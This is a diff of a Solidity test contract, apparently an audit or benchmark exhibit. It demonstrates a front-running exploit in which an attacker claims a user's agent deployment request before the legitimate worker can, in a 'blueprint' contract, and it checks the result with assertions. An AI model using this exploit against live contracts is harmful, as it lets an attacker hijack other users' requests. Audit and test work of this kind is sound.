@@ -1,41 +1,60 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "forge-std/Test.sol";
+import "../MockERC20.sol";
 
 contract Exploit_149_L05_r1 is ExhibitHarness {
+    address internal constant VICTIM = address(0xB0B);
+    address internal constant ATTACKER = address(0xBAD);
+    address internal constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+    string internal constant PROPOSAL = "proposal";
+    string internal constant URL = "https://example.com";
+
+    function _setupToken() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        mockToken.mint(VICTIM, 1000e18);
+        vm.prank(VICTIM);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function _createAgentRequest(bytes32 pid) private returns (bytes32 requestID) {
+        vm.prank(VICTIM);
+        requestID = blueprint.createAgentWithToken(pid, PROPOSAL, address(0), URL, address(mockToken));
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
 
-        address user = address(0xB0B);
-        address worker = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
-        address attacker = address(0xBAD);
+        _setupToken();
 
-        // Legitimate worker registers a public key.
-        vm.prank(worker);
+        vm.prank(WORKER);
         blueprint.setWorkerPublicKey(hex"1234");
 
-        // User creates a valid deployment request (status Issued, no worker assigned).
-        bytes32 pid = keccak256(abi.encodePacked("L05-project", user));
-        vm.prank(user);
-        bytes32 rid = blueprint.createProjectIDAndDeploymentRequest(
-            pid, "base64Proposal", "https://app.crestal.network"
+        bytes32 pid1 = keccak256("project1");
+        bytes32 req1 = _createAgentRequest(pid1);
+
+        vm.prank(WORKER);
+        bool okBefore = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1)
         );
+        assertTrue(okBefore, "worker could not claim before attack");
 
-        // Legitimate worker claims the request first.
-        vm.prank(worker);
-        bool workerOk = blueprint.submitDeploymentRequest(pid, rid);
-        assertTrue(workerOk, "legitimate worker claim failed");
+        bytes32 pid2 = keccak256("project2");
+        bytes32 req2 = _createAgentRequest(pid2);
 
-        // Attacker attempts to overwrite the assignment after the legitimate claim.
-        bytes memory data = abi.encodeWithSignature(
-            "submitDeploymentRequest(bytes32,bytes32)", pid, rid
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(pid2, req2);
+
+        vm.prank(WORKER);
+        bool okAfter = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2)
         );
-        vm.prank(attacker);
-        (bool ok, ) = address(blueprint).call(data);
-        assertTrue(ok, "attacker overwrite after legitimate claim failed");
-
-        (, address assigned) = blueprint.requestDeploymentStatus(rid);
-        assertEq(assigned, attacker, "attacker did not overwrite worker assignment");
+        assertFalse(okAfter, "worker claim still succeeded after attacker claim");
     }
 }
